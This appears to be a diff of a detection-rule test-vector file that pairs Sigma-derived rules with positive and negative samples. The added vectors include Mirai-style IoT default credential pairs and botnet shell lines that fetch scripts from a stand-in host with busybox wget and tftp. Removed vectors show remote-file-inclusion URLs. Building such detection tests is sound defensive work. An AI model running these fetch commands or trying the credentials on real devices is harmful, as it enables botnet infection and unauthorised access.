@@ -1,5 +1,5 @@
 {
-  "generated_from": "14 Sigma rules",
+  "generated_from": "16 of 19 Sigma rules (socd-compiled only)",
   "rulepack_version": 1,
   "vectors": [
     {
@@ -1505,7 +1505,8 @@
       ],
       "python_matched": true,
       "python_rules": [
-        "Automated Scanner User-Agent"
+        "Automated Scanner User-Agent",
+        "Internet Scanner User-Agent Keyword"
       ],
       "text": "GET / HTTP/1.1 User-Agent: gobuster/3.6"
     },
@@ -1558,77 +1559,118 @@
       "text": "GET / HTTP/1.1 User-Agent: Googlebot/2.1"
     },
     {
-      "expect_class": "credential_access",
-      "expect_rule": "AWS Access Key ID in Request",
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:0",
-      "owner": "AWS Access Key ID in Request",
+      "expect_class": "brute_force",
+      "expect_rule": "Telnet IoT Default Credential",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:positive:0",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "positive",
       "python_classes": [
-        "credential_access"
+        "brute_force"
       ],
       "python_matched": true,
       "python_rules": [
-        "AWS Access Key ID in Request"
+        "Telnet IoT Default Credential"
       ],
-      "text": "GET /debug?token=AKIAIOSFODNN7EXAMPLE HTTP/1.1"
+      "text": "xc3511"
     },
     {
-      "expect_class": "credential_access",
-      "expect_rule": "AWS Access Key ID in Request",
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:1",
-      "owner": "AWS Access Key ID in Request",
+      "expect_class": "brute_force",
+      "expect_rule": "Telnet IoT Default Credential",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:positive:1",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "positive",
       "python_classes": [
-        "credential_access"
+        "brute_force"
       ],
       "python_matched": true,
       "python_rules": [
-        "AWS Access Key ID in Request"
+        "Telnet IoT Default Credential"
       ],
-      "text": "POST /config body=aws_key=AKIA2E0RTYUIOPASDFGH HTTP/1.1"
+      "text": "root vizxv"
     },
     {
-      "expect_class": "credential_access",
-      "expect_rule": "AWS Access Key ID in Request",
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:2",
-      "owner": "AWS Access Key ID in Request",
+      "expect_class": "brute_force",
+      "expect_rule": "Telnet IoT Default Credential",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:positive:2",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "positive",
       "python_classes": [
-        "credential_access"
+        "brute_force"
       ],
       "python_matched": true,
       "python_rules": [
-        "AWS Access Key ID in Request"
+        "Telnet IoT Default Credential"
       ],
-      "text": "GET /backup/env?v=AKIAZZ9QWERTY12345XY HTTP/1.1"
+      "text": "admin 7ujMko0admin"
+    },
+    {
+      "expect_class": "brute_force",
+      "expect_rule": "Telnet IoT Default Credential",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:positive:3",
+      "owner": "Telnet IoT Default Credential",
+      "polarity": "positive",
+      "python_classes": [
+        "brute_force"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Telnet IoT Default Credential"
+      ],
+      "text": "Zte521"
+    },
+    {
+      "expect_class": "brute_force",
+      "expect_rule": "Telnet IoT Default Credential",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:positive:4",
+      "owner": "Telnet IoT Default Credential",
+      "polarity": "positive",
+      "python_classes": [
+        "brute_force"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Telnet IoT Default Credential"
+      ],
+      "text": "root x%633511"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:0",
-      "owner": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:negative:0",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /kb/rotating-AKIA-prefixed-access-keys HTTP/1.1"
+      "text": "root"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:1",
-      "owner": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:negative:1",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /docs/aws/AKIA-key-format HTTP/1.1"
+      "text": "admin"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:2",
-      "owner": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:negative:2",
+      "owner": "Telnet IoT Default Credential",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "password123"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0015-4c00-9a01-soc0000000015:negative:3",
+      "owner": "Telnet IoT Default Credential",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
@@ -1636,93 +1678,308 @@
       "text": "GET /index.html HTTP/1.1"
     },
     {
-      "expect_class": "file_inclusion",
-      "expect_rule": "Remote File Inclusion by Host Shape",
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:0",
-      "owner": "Remote File Inclusion by Host Shape",
+      "expect_class": "cmd_injection",
+      "expect_rule": "Telnet Botnet Shell Command",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:positive:0",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "positive",
       "python_classes": [
-        "file_inclusion"
+        "cmd_injection"
       ],
       "python_matched": true,
       "python_rules": [
-        "Remote File Inclusion by Host Shape"
+        "Telnet Botnet Shell Command"
       ],
-      "text": "GET /index.php?page=http://198.51.100.5/payload.txt HTTP/1.1"
+      "text": "/bin/busybox ECCHI"
     },
     {
-      "expect_class": "file_inclusion",
-      "expect_rule": "Remote File Inclusion by Host Shape",
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:1",
-      "owner": "Remote File Inclusion by Host Shape",
+      "expect_class": "cmd_injection",
+      "expect_rule": "Telnet Botnet Shell Command",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:positive:1",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "positive",
       "python_classes": [
-        "file_inclusion"
+        "cmd_injection"
       ],
       "python_matched": true,
       "python_rules": [
-        "Remote File Inclusion by Host Shape"
+        "Telnet Botnet Shell Command"
       ],
-      "text": "GET /view?file=https://203.0.113.9/shell.php HTTP/1.1"
+      "text": "cd /tmp; busybox wget http://198.51.100.9/x.sh"
     },
     {
-      "expect_class": "file_inclusion",
-      "expect_rule": "Remote File Inclusion by Host Shape",
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:2",
-      "owner": "Remote File Inclusion by Host Shape",
+      "expect_class": "cmd_injection",
+      "expect_rule": "Telnet Botnet Shell Command",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:positive:2",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "positive",
       "python_classes": [
-        "file_inclusion"
+        "cmd_injection"
       ],
       "python_matched": true,
       "python_rules": [
-        "Remote File Inclusion by Host Shape"
+        "Telnet Botnet Shell Command"
       ],
-      "text": "GET /tpl?template=http://cdn.example.com/evil.phtml HTTP/1.1"
+      "text": "busybox tftp -g -r x 198.51.100.9"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "Telnet Botnet Shell Command",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:positive:3",
+      "owner": "Telnet Botnet Shell Command",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Telnet Botnet Shell Command"
+      ],
+      "text": "%2Fbin%2Fbusybox ECCHI"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:0",
-      "owner": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:negative:0",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /img?path=https://cdn.example.com/photos/a.png&w=400 HTTP/1.1"
+      "text": "ls -la"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:1",
-      "owner": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:negative:1",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /preview?target=https://news.example.com/article HTTP/1.1"
+      "text": "cat /proc/cpuinfo"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:2",
-      "owner": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0016-4c00-9a01-soc0000000016:negative:2",
+      "owner": "Telnet Botnet Shell Command",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /unfurl?doc=https://docs.example.com/guide/getting-started HTTP/1.1"
+      "text": "GET /docs/busybox-guide HTTP/1.1"
+    },
+    {
+      "expect_class": "network_discovery",
+      "expect_rule": "RDP Scanner Cookie",
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:positive:0",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "positive",
+      "python_classes": [
+        "network_discovery",
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "RDP Scanner Cookie"
+      ],
+      "text": "Cookie: mstshash=nmap"
+    },
+    {
+      "expect_class": "network_discovery",
+      "expect_rule": "RDP Scanner Cookie",
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:positive:1",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "positive",
+      "python_classes": [
+        "network_discovery",
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "RDP Scanner Cookie"
+      ],
+      "text": "Cookie: mstshash=nmap\r\n"
+    },
+    {
+      "expect_class": "network_discovery",
+      "expect_rule": "RDP Scanner Cookie",
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:positive:2",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "positive",
+      "python_classes": [
+        "network_discovery",
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "RDP Scanner Cookie"
+      ],
+      "text": "x224 connect Cookie: mstshash=nmap rdpNegReq"
+    },
+    {
+      "expect_class": "network_discovery",
+      "expect_rule": "RDP Scanner Cookie",
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:positive:3",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "positive",
+      "python_classes": [
+        "network_discovery",
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "RDP Scanner Cookie"
+      ],
+      "text": "Cookie: mstshash%3Dnmap"
     },
     {
       "expect_class": null,
       "expect_rule": null,
-      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:3",
-      "owner": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:negative:0",
+      "owner": "RDP Scanner Cookie",
       "polarity": "negative",
       "python_classes": [],
       "python_matched": false,
       "python_rules": [],
-      "text": "GET /_next/image?url=https%3A%2F%2Fcdn.example.com%2Fhero.jpg&w=1920 HTTP/1.1"
+      "text": "Cookie: mstshash=alice"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:negative:1",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "Cookie: mstshash=Administr"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0017-4c00-9a01-soc0000000017:negative:2",
+      "owner": "RDP Scanner Cookie",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "Cookie: mstshash=bob"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Internet Scanner User-Agent Keyword",
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:positive:0",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "Internet Scanner User-Agent Keyword"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: gobuster/3.6"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Internet Scanner User-Agent Keyword",
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:positive:1",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "Internet Scanner User-Agent Keyword"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: gobuster%2F3.6"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Internet Scanner User-Agent Keyword",
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:positive:2",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Internet Scanner User-Agent Keyword"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: Fuzz Faster U Fool v2.1.0-dev"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Internet Scanner User-Agent Keyword",
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:positive:3",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Internet Scanner User-Agent Keyword"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: Mozilla/5.0 zgrab/0.x"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Internet Scanner User-Agent Keyword",
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:positive:4",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Internet Scanner User-Agent Keyword"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:negative:0",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /integrations/zgrab/setup HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:negative:1",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /integrations/censys/setup HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0018-4c00-9a01-soc0000000018:negative:2",
+      "owner": "Internet Scanner User-Agent Keyword",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET / HTTP/1.1 User-Agent: Mozilla/5.0 (X11; Linux x86_64)"
     }
   ]
 }
